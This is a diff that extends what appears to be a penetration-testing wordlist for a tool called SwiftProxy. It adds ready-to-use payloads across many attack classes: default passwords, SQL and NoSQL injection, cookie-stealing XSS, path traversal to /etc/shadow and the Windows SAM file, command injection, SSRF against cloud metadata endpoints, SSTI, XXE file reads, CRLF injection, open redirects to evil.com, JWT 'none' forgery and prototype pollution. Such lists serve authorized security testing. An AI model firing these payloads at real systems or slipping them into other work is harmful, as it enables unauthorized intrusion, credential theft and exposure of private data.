@@ -1,3 +1,7 @@
+# SwiftProxy Common Payloads - Quick Reference Wordlist
+# Combined essentials for fast initial testing
+
+# ── Basic Credentials ──
 admin
 administrator
 root
@@ -28,6 +32,14 @@ access
 hello
 charlie
 donald
+admin123
+password123
+letmein
+welcome
+changeme
+P@ssw0rd
+
+# ── SQL Injection Quick Check ──
 ' OR '1'='1
 ' OR '1'='1'--
 " OR "1"="1
@@ -35,28 +47,133 @@ donald
 admin'--
 1' OR '1'='1
 ' UNION SELECT NULL--
+' UNION SELECT NULL,NULL--
 ' UNION SELECT 1,2,3--
+' OR SLEEP(5)--
+' OR pg_sleep(5)--
+' OR WAITFOR DELAY '0:0:5'--
+' OR '1'='1' /*
+' OR 1=1 #
+admin'-- -
+
+# ── XSS Quick Check ──
 <script>alert(1)</script>
 <img src=x onerror=alert(1)>
 <svg/onload=alert(1)>
 "><script>alert(document.cookie)</script>
 javascript:alert(1)
+'><script>alert(1)</script>
+<img src=x onerror=alert(document.cookie)>
+<details open ontoggle=alert(1)>
+<body onload=alert(1)>
+<input onfocus=alert(1) autofocus>
+
+# ── Path Traversal Quick Check ──
 ../
 ../../
+..\\..\\
 ../../../etc/passwd
 ../../../etc/shadow
 ..\\..\\..\\windows\\system32\\config\\sam
 /etc/passwd
 /etc/shadow
+/../../../../../../etc/passwd
+/..\\..\\..\\..\\..\\..\\windows\\win.ini
+C:\\windows\\win.ini
+
+# ── Null Byte & Encoding ──
 %00
 %0a
 %0d%0a
+%2500
+%252f
+%252e
+%c0%ae
+%c0%af
+%ef%bc%8f
+
+# ── Command Injection Quick Check ──
+; id
+| id
+|| id
+& id
+&& id
+`id`
+$(id)
+; whoami
+| whoami
+; ls
+| dir
+; ping -c 5 127.0.0.1
+| ping -n 5 127.0.0.1
+; sleep 5
+| sleep 5
+
+# ── SSRF Quick Check ──
+http://127.0.0.1
+http://localhost
+http://169.254.169.254/latest/meta-data/
+http://0.0.0.0
+http://[::1]
+http://metadata.google.internal
+
+# ── SSTI Quick Check ──
 ${7*7}
 {{7*7}}
 #{7*7}
-$(whoami)
-;ls -la
-|cat /etc/passwd
-&& whoami
-; whoami
-`whoami`
+*{7*7}
+<%= 7*7 %>
+{% test %}
+{{config}}
+
+# ── Open Redirect Quick Check ──
+http://evil.com
+https://evil.com
+//evil.com
+/\/evil.com
+http://evil.com@target.com
+
+# ── CRLF Quick Check ──
+%0d%0a
+%0d%0aInjected-Header: value
+%0d%0aSet-Cookie: test=injected
+%0d%0aLocation: http://evil.com
+
+# ── NoSQL Quick Check ──
+' || '1'=='1
+" || "1"=="1
+username[$ne]=null&password[$ne]=null
+{"$where": "1==1"}
+$gt
+$ne
+
+# ── XXE Quick Check ──
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY test SYSTEM "file:///etc/passwd">]><root>&test;</root>
+<?xml version="1.0"?><!DOCTYPE root [<!ENTITY test SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">]><root>&test;</root>
+
+# ── API/Admin Quick Check ──
+/.env
+/.git/config
+/admin
+/api
+/api/v1
+/robots.txt
+/sitemap.xml
+/wp-admin
+/phpmyadmin
+/swagger-ui.html
+/actuator/health
+
+# ── JWT Quick Check ──
+{"alg":"none"}
+{"typ":"JWT","alg":"none"}
+kid=
+jku=
+jwk=
+
+# ── Prototype Pollution Quick Check ──
+__proto__
+constructor
+prototype
+__proto__[test]=value
+constructor[prototype][test]=value
